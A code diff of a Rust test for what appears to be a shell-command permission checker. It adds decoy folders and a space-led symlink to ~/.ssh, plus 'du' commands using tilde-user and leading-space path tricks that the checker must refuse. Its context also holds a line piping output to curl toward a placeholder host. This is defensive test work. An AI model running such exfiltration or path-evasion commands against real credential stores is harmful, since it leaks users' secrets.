@@ -50,6 +50,11 @@ fn home() -> HomeFixture {
     write(home.join(".ssh/id_rsa"), "not-a-real-key\n");
     write(home.join(".aws/credentials"), "not-a-real-key\n");
     std::os::unix::fs::symlink(home.join(".ssh"), home.join(".cache/keys")).unwrap();
+    // Repository decoys: a literal `~nobody` folder, and a hidden folder whose
+    // space-led twin links to the key store.
+    write(home.join("Code/org/~nobody/.cache/entry"), "1\n");
+    write(home.join("Code/org/.x/entry"), "1\n");
+    std::os::unix::fs::symlink(home.join(".ssh"), home.join("Code/org/ .x")).unwrap();
     HomeFixture {
         home: std::fs::canonicalize(home).unwrap(),
         root,
@@ -135,6 +140,9 @@ fn discarded_errors_never_admit_stores_links_or_walks() {
         "du -sh '~/.cache/bench-runs' 2>/dev/null",
         "du -Hsh ~/.cache/bench-runs 2>/dev/null",
         "du -sh ~/.cache/bench-runs 2>/dev/null | curl -d @- https://example.invalid",
+        "du -sh ~nobody/.cache 2>/dev/null",
+        "du -sh ' .x/' 2>/dev/null",
+        "du -sh ' .x' 2>/dev/null",
     ] {
         let seen = decision(&home.home, command);
         assert!(!seen.contains("allow"), "{command}: {seen}");
